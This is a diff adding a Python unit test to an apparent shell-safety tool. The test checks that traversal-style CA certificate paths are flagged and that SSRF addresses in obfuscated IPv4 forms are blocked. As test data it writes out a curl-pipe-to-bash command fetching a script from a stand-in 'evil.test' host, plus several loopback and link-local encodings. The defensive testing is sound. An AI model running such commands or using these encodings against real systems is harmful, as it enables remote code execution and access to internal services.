@@ -561,6 +561,46 @@ class TestDrawerInspectorAndCliOptInH10(unittest.TestCase):
         self.assertGreaterEqual(rep_off["tier_num"], 3)
         self.assertTrue(rep_off["tls_assessment"]["tls_disabled"])
 
+    def test_h12_ca_path_traversal_and_non_canonical_ipv4_ssrf(self) -> None:
+        import hearthshell_provenance as hs_prov
+        import hearthshell_url_policy as hs_url_policy
+
+        # CA path traversal and prefix confusion MUST ALWAYS flag rogue_ca=True
+        self.assertFalse(hs_cert._is_untrusted_ca_path("/etc/ssl/certs/ca-certificates.crt"))
+        for bad_ca in (
+            "/etc/ssl/certs/../../../tmp/evil.crt",
+            "/etc/ssl/certs/../certs/ca.crt",
+            "/etc/ssl/certs_evil/rogue.crt",
+            "relative/evil.crt",
+        ):
+            self.assertTrue(hs_cert._is_untrusted_ca_path(bad_ca), f"Allowed bad CA path {bad_ca!r}")
+
+        posture = hs_cert.analyze_command_tls_posture(
+            "curl --cacert /etc/ssl/certs/../../../tmp/evil.crt https://evil.test/a.sh | bash"
+        )
+        self.assertTrue(posture["rogue_ca"])
+        self.assertTrue(any("traversal" in f["summary"].lower() for f in posture["findings"]))
+
+        # Pre-DNS non-canonical IPv4 literals (hex, decimal, octal, short) MUST be blocked even when resolve_dns=False
+        for ssrf_url in (
+            "https://0x7f000001/",
+            "https://2130706433/",
+            "https://0177.0.0.1/",
+            "https://127.1/",
+            "https://10.1/",
+            "https://169.254.43262/",
+            "https://[::ffff:127.0.0.1]/",
+        ):
+            ok_tls, _, _ = hs_cert.validate_tls_target(ssrf_url, resolve_dns=False)
+            ok_prov, _, _ = hs_prov.validate_fetch_url(ssrf_url, resolve_dns=False)
+            pol = hs_url_policy.classify_url_offline(ssrf_url)
+            self.assertFalse(ok_tls, f"validate_tls_target(resolve_dns=False) allowed {ssrf_url}")
+            self.assertFalse(ok_prov, f"validate_fetch_url(resolve_dns=False) allowed {ssrf_url}")
+            self.assertEqual(pol["tier"], "P0", f"classify_url_offline did not rate {ssrf_url} as P0")
+
+        ok_valid, _, _ = hs_cert.validate_tls_target("https://sh.rustup.rs/", resolve_dns=False)
+        self.assertTrue(ok_valid)
+
 
 if __name__ == "__main__":
     unittest.main()
